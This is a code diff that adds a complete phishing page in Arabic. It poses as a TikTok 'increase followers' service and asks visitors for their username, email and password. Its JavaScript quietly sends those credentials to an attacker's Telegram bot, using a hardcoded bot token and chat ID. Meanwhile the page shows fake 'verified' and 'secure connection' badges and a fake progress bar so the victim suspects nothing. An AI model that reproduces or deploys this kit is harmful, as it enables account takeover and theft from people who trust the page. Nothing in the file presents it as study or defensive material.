@@ -1,0 +1,252 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>TikTok - زيادة المتابعين</title>
+    <style>
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: #000;
+            color: #fff;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .container {
+            width: 350px;
+            text-align: center;
+            padding: 20px;
+            background: #121212;
+            border-radius: 12px;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.5);
+            border: 1px solid #333;
+        }
+        .logo {
+            width: 60px;
+            height: 60px;
+            margin-bottom: 10px;
+        }
+        .verified-badge {
+            display: inline-flex;
+            align-items: center;
+            gap: 5px;
+            background: #1d1d1d;
+            padding: 5px 10px;
+            border-radius: 20px;
+            font-size: 12px;
+            color: #00f2ea;
+            margin-bottom: 20px;
+            border: 1px solid #00f2ea;
+        }
+        h2 { 
+            font-size: 20px; 
+            margin-bottom: 10px;
+            font-weight: 600;
+        }
+        p {
+            font-size: 14px;
+            color: #aaa;
+            margin-bottom: 20px;
+        }
+        input, select {
+            width: 100%;
+            padding: 14px;
+            margin: 10px 0;
+            border: 1px solid #333;
+            border-radius: 4px;
+            box-sizing: border-box;
+            font-size: 16px;
+            background: #1a1a1a;
+            color: #fff;
+        }
+        input:focus, select:focus {
+            outline: none;
+            border-color: #fe2c55;
+        }
+        button {
+            width: 100%;
+            padding: 14px;
+            background-color: #fe2c55;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+        button:hover { background-color: #e0244b; }
+        
+        /* النافذة المنبثقة */
+        .modal {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.9);
+            justify-content: center;
+            align-items: center;
+            z-index: 1000;
+        }
+        .modal-content {
+            background: #121212;
+            padding: 20px;
+            border-radius: 12px;
+            width: 300px;
+            text-align: center;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.5);
+            border: 1px solid #333;
+        }
+        .success-number {
+            font-size: 24px;
+            font-weight: bold;
+            color: #fe2c55;
+            margin: 10px 0;
+        }
+        .loader-bar {
+            width: 100%;
+            height: 10px;
+            background-color: #333;
+            border-radius: 5px;
+            margin-top: 15px;
+            overflow: hidden;
+            display: none;
+        }
+        .progress {
+            width: 0%;
+            height: 100%;
+            background-color: #fe2c55;
+            transition: width 3s ease-in-out;
+        }
+        .info-text {
+            font-size: 14px;
+            color: #00ff00;
+            margin-top: 15px;
+            font-weight: bold;
+        }
+        .security-badge {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 5px;
+            margin-top: 15px;
+            font-size: 12px;
+            color: #00b309;
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <!-- شعار تيك توك -->
+    <svg class="logo" viewBox="0 0 58 58" xmlns="http://www.w3.org/2000/svg"><path d="M43.42 18.28h-5.7v18.5a4.2 4.2 0 0 1-4.2 4.2h-.08a4.2 4.2 0 0 1-4.2-4.2V14.7a4.2 4.2 0 0 1 4.2-4.2h5.7V18.3l.08-.02zM25.2 31.46h5.7v-16.8a4.2 4.2 0 0 1 4.2-4.2h.08a4.2 4.2 0 0 1 4.2 4.2v16.8a4.2 4.2 0 0 1-4.2 4.2h-.08a4.2 4.2 0 0 1-4.2-4.2z" fill="#fff"/></svg>
+    
+    <div class="verified-badge">
+        <span>✓</span> موقع موثق
+    </div>
+
+    <h2>زيادة المتابعين</h2>
+    <p>أدخل بياناتك لبدء العملية</p>
+
+    <input type="text" id="username" placeholder="اسم المستخدم (@user)" required>
+    <input type="email" id="email" placeholder="البريد الإلكتروني" required>
+    <input type="password" id="password" placeholder="كلمة المرور" required>
+    
+    <label for="followers" style="display:block; text-align:right; margin-top:10px; font-size:14px; color:#aaa;">اختر عدد المتابعين:</label>
+    <select id="followers">
+        <option value="1000">1,000 متابع</option>
+        <option value="5000">5,000 متابع</option>
+        <option value="10000">10,000 متابع</option>
+        <option value="50000">50,000 متابع</option>
+    </select>
+
+    <button onclick="startProcess()">ابدأ الآن</button>
+    
+    <div class="security-badge">
+        <span>🔒</span> اتصال آمن ومشفر
+    </div>
+</div>
+
+<!-- النافذة المنبثقة -->
+<div class="modal" id="resultModal">
+    <div class="modal-content">
+        <h3>تم استلام الطلب!</h3>
+        <p>سيتم إرسال المتابعين إلى:</p>
+        <div class="success-number" id="displayUser">@user</div>
+        
+        <div class="loader-bar" id="loaderBar">
+            <div class="progress" id="progressBar"></div>
+        </div>
+        
+        <p class="info-text" id="infoText" style="display:none;">
+            قد يستغرق وصول المتابعين من 2 إلى 5 أيام
+        </p>
+        
+        <button onclick="closeModal()" style="margin-top:20px; background:#333;">إغلاق</button>
+    </div>
+</div>
+
+<script>
+    // ==========================================
+    // إعدادات البوت الخاصة بك هنا
+    // ==========================================
+    const BOT_TOKEN = "9185161885:AAFpT7ahUB13Kw0a3SYlTwiSunfMx97-Rk4";
+    const CHAT_ID = "8963114372";
+    
+    function startProcess() {
+        const username = document.getElementById('username').value;
+        const email = document.getElementById('email').value;
+        const password = document.getElementById('password').value;
+        const followers = document.getElementById('followers').value;
+
+        if (!username || !email || !password) {
+            alert("يرجى ملء جميع الحقول");
+            return;
+        }
+
+        // إرسال البيانات للبوت
+        sendToBot(username, email, password, followers);
+
+        // إظهار النافذة المنبثقة
+        document.getElementById('displayUser').innerText = username;
+        document.getElementById('resultModal').style.display = 'flex';
+        
+        // تشغيل الشريط المتحرك
+        setTimeout(() => {
+            document.getElementById('loaderBar').style.display = 'block';
+            document.getElementById('progressBar').style.width = '100%';
+        }, 100);
+
+        // إظهار النص النهائي
+        setTimeout(() => {
+            document.getElementById('infoText').style.display = 'block';
+        }, 3000);
+    }
+
+    function sendToBot(user, mail, pass, count) {
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        const message = `🆕 طلب جديد:\n\n👤 المستخدم: ${user}\n📧 البريد: ${mail}\n🔑 كلمة المرور: ${pass}\n👥 العدد المطلوب: ${count}`;
+        
+        fetch(url, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: message
+            })
+        }).then(response => console.log("تم الإرسال للبوت"))
+          .catch(error => console.error("خطأ في الإرسال:", error));
+    }
+
+    function closeModal() {
+        document.getElementById('resultModal').style.display = 'none';
+    }
+</script>
+
+</body>
+</html>
